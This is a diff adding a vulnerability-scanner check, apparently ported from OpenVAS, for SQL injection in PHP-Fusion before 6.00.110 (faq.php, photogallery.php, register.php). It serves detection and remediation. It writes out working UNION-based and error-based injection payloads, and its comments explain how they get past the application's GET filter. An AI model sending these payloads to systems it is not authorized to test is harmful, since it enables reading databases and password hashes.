@@ -1,0 +1,227 @@
+# PHP-Fusion < 6.00.110 — faq.php cat_id, photogallery.php album and register.php
+# activate SQL injection (CVE-2005-3161, CVE-2005-3160).
+#
+# Source read: PHP-Fusion 6.00.109 vs 6.00.110 (github.com/PHPFusion/Archive,
+# branches 6.00.109 / 6.00.110). The 6.00.110 fix adds, in this order:
+#   faq.php           isNum($cat_id) check: redirect() -> fallback() (redirect() is a
+#                     bare header("Location") with no exit, so 6.00.109 still runs
+#                     SELECT * FROM faq_cats WHERE faq_cat_id='$cat_id' and prints
+#                     faq_cat_name in the "FAQ: <name>" table title);
+#   photogallery.php  new isNum($album) / isNum($photo) checks (none in 6.00.109);
+#                     the album query selects ta.* (4 columns) + COUNT/MAX/user_name
+#                     and prints album_title;
+#   register.php      preg_match("/^[0-9a-z]{32}$/", $activate) before
+#                     SELECT * FROM new_users WHERE user_code='$activate'.
+# dbquery() echoes mysql_error() whenever a query fails.
+# maincore.php die()s on any GET value holding a double quote or a "(...)" group,
+# so every payload goes in the POST body (extract($_REQUEST) / register_globals
+# turn it into the same variable).
+#
+# Detection:
+#   - faq.php     POST cat_id=' UNION SELECT 1,a*b-- -              (faq_cats: 2 cols)
+#   - photogallery.php POST album=' GROUP BY album_id UNION SELECT 1,a*b,a*b,1,1,1,1-- -
+#     (7 cols; the GROUP BY is needed: the album query has COUNT()/MAX(), so without
+#     it the first SELECT always returns one all-NULL row and hides ours)
+#     QoD 97 each when the page shows the product a*b of two random 6-digit numbers,
+#     computed by the database and never present in the request. Read-only: no
+#     table is referenced, nothing is extracted (photo= is not used: it runs an
+#     UPDATE of the view counter first).
+#   - register.php POST activate=<t1>' <t2>  -> QoD 75 when the page shows the MySQL
+#     syntax error quoting the query text after our quote ("near '<t2>'"). Only
+#     sent when faq.php gave no proof (same CVE).
+#
+# Better than the source NASL: the NASL's register.php exploit makes the UNION
+# row a serialized user record, so a vulnerable site INSERTs a new user account
+# (a write on the target, and an account left behind). This feed never returns a
+# row from new_users: it uses an error-based register.php probe, and proves the
+# injection with a computed value on two read-only pages, one of them
+# (photogallery.php, CVE-2005-3160) not covered by the NASL. It also tries the
+# usual install directories (the NASL relies on a separate product detection).
+# CVE-2005-3157 / CVE-2005-3158 (messages.php, members only), also named by the
+# source issue, are not covered: no unauthenticated probe reaches them. They stay
+# out of cves: (exclude_cve matches on overlap) and are kept in references only.
+#
+# Source: OpenVAS/Greenbone NVT pre2008/php_fusion_6_00_110.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.20009, GPL-2.0-only).
+uid: 264a9408-6887-4fbf-8379-6ad2a1ea1ae0
+name: "PHP-Fusion < 6.00.110 faq.php, photogallery.php and register.php SQL Injection"
+description: |
+  PHP-Fusion before 6.00.110 puts the cat_id parameter of faq.php, the album
+  parameter of photogallery.php and the activate parameter of register.php into
+  quoted SQL queries without validating them. An unauthenticated attacker can read
+  the whole database, including user password hashes, and through register.php
+  create a user account.
+
+  This check posts to faq.php and photogallery.php, at the web root and the usual
+  install directories, a value that closes the quote and appends a UNION SELECT of
+  an expression multiplying two random numbers. The vulnerability is confirmed
+  when the page shows the product computed by the database, which never appears
+  in the request. When faq.php gives no proof, it also posts to register.php an
+  activation code containing a quote and checks for the database syntax error
+  quoting the text that follows it. No table data is read and nothing is written.
+cves: [CVE-2005-3161, CVE-2005-3160]
+# NVD publishes only a CVSS v2 base score (7.5) for both CVEs.
+cvss: 7.5
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [php-fusion, phpfusion, sqli, union-based, error-based, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2005-3161"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2005-3160"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2005-3157"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2005-3158"
+  - "https://github.com/PHPFusion/Archive/tree/6.00.110"
+  # OpenVAS/Greenbone NASL pre2008/php_fusion_6_00_110.nasl (GPL-2.0-only)
+
+steps:
+  # ── Random operands, markers and the URL-encoded POST bodies ──────────────
+  - id: gen-proof
+    action: script
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      let c = rand_int(100000, 999999);
+      let d = rand_int(100000, 999999);
+      let t1 = rand_str(8);
+      let t2 = "noctis" + rand_hex(6);
+      #{ faq_want: "" + (a * b),
+         faq_expr: a + "*" + b,
+         faq_body: "cat_id=%27%20UNION%20SELECT%201%2C" + a + "*" + b + "--%20-",
+         alb_want: "" + (c * d),
+         alb_expr: c + "*" + d,
+         alb_body: "album=%27%20GROUP%20BY%20album_id%20UNION%20SELECT%201%2C" + c + "*" + d + "%2C" + c + "*" + d + "%2C1%2C1%2C1%2C1--%20-",
+         tail: t2,
+         reg_body: "activate=" + t1 + "%27%20" + t2 }
+    store_as: sc
+
+  # ── Every step below runs once per install directory (loop group) ────────
+  # Pre-initialise the replies: a refused connection must not leave store_as
+  # unset (an undefined variable aborts the whole test).
+  - id: init-faq
+    action: set_var
+    var_name: faq_resp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/php-fusion", "/phpfusion", "/fusion", "/files", "/cms", "/portal"]
+
+  - id: init-alb
+    action: set_var
+    var_name: alb_resp
+    var_value: {status: 0, body: ""}
+
+  - id: init-reg
+    action: set_var
+    var_name: reg_resp
+    var_value: {status: 0, body: ""}
+
+  - id: probe-faq
+    action: http_request
+    method: POST
+    path: "{{dir}}/faq.php"
+    port: "{{port}}"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "{{sc.faq_body}}"
+    follow_redirects: false
+    tls_insecure: true
+    timeout_secs: 15
+    store_as: faq_resp
+
+  - id: check-faq
+    action: script
+    code: |
+      let body = if type_of(faq_resp.body) == "string" { faq_resp.body } else { "" };
+      // the product alone, not inside a longer number
+      if ereg("(^|[^0-9])" + sc.faq_want + "([^0-9]|$)", body) { dir + "/faq.php" } else { "" }
+    store_as: faq_hit
+
+  # The two other pages only where faq.php exists (a PHP-Fusion install).
+  - id: probe-album
+    action: http_request
+    condition: "faq_resp.status != 0 && faq_resp.status != 404"
+    method: POST
+    path: "{{dir}}/photogallery.php"
+    port: "{{port}}"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "{{sc.alb_body}}"
+    follow_redirects: false
+    tls_insecure: true
+    timeout_secs: 15
+    store_as: alb_resp
+
+  - id: check-album
+    action: script
+    code: |
+      let body = if type_of(alb_resp.body) == "string" { alb_resp.body } else { "" };
+      if ereg("(^|[^0-9])" + sc.alb_want + "([^0-9]|$)", body) { dir + "/photogallery.php" } else { "" }
+    store_as: alb_hit
+
+  - id: probe-register
+    action: http_request
+    condition: "faq_hit == \"\" && faq_resp.status != 0 && faq_resp.status != 404"
+    method: POST
+    path: "{{dir}}/register.php"
+    port: "{{port}}"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "{{sc.reg_body}}"
+    follow_redirects: false
+    tls_insecure: true
+    timeout_secs: 15
+    store_as: reg_resp
+
+  - id: check-register
+    action: script
+    code: |
+      let body = if type_of(reg_resp.body) == "string" { reg_resp.body } else { "" };
+      // the server's own syntax error, quoting the text after our quote
+      if faq_hit == "" && ereg("error in your SQL syntax.{0,160}near '" + sc.tail + "'", body) { dir + "/register.php" } else { "" }
+    store_as: reg_hit
+
+  - id: report-faq
+    action: match
+    source: faq_hit
+    pattern: "faq\\.php$"
+    on_match:
+      finding:
+        title: "PHP-Fusion < 6.00.110 faq.php cat_id SQL Injection (CVE-2005-3161)"
+        description: "An unauthenticated POST to faq.php with cat_id closing the SQL quote and appending a UNION SELECT of a multiplication of two random numbers returned the product computed by the database: cat_id reaches the SQL query, so an attacker can read the whole database, including user password hashes."
+        remediation: "Upgrade PHP-Fusion to 6.00.110 or later (any supported release), which rejects a non-numeric cat_id before the query."
+        cves: [CVE-2005-3161]
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "POST {{faq_hit}} cat_id=' UNION SELECT 1,{{sc.faq_expr}}-- - returned the database-computed value {{sc.faq_want}}"
+
+  - id: report-album
+    action: match
+    source: alb_hit
+    pattern: "photogallery\\.php$"
+    on_match:
+      finding:
+        title: "PHP-Fusion < 6.00.110 photogallery.php album SQL Injection (CVE-2005-3160)"
+        description: "An unauthenticated POST to photogallery.php with album closing the SQL quote and appending a UNION SELECT of a multiplication of two random numbers returned the product computed by the database: album reaches the SQL query, so an attacker can read the whole database, including user password hashes."
+        remediation: "Upgrade PHP-Fusion to 6.00.110 or later (any supported release), which rejects a non-numeric album or photo before the query."
+        cves: [CVE-2005-3160]
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "POST {{alb_hit}} album=' GROUP BY album_id UNION SELECT 1,{{sc.alb_expr}},{{sc.alb_expr}},1,1,1,1-- - returned the database-computed value {{sc.alb_want}}"
+
+  - id: report-register
+    action: match
+    source: reg_hit
+    pattern: "register\\.php$"
+    on_match:
+      finding:
+        title: "PHP-Fusion < 6.00.110 register.php activate SQL Injection (CVE-2005-3161)"
+        description: "An unauthenticated POST to register.php with an activation code containing a single quote made the database report a syntax error quoting the text after that quote: activate reaches the SQL query unvalidated, so an attacker can read the database and create a user account."
+        remediation: "Upgrade PHP-Fusion to 6.00.110 or later (any supported release), which only accepts a 32-character [0-9a-z] activation code."
+        cves: [CVE-2005-3161]
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{reg_hit}} activate=<random>' {{sc.tail}} returned a MySQL syntax error near '{{sc.tail}}'"
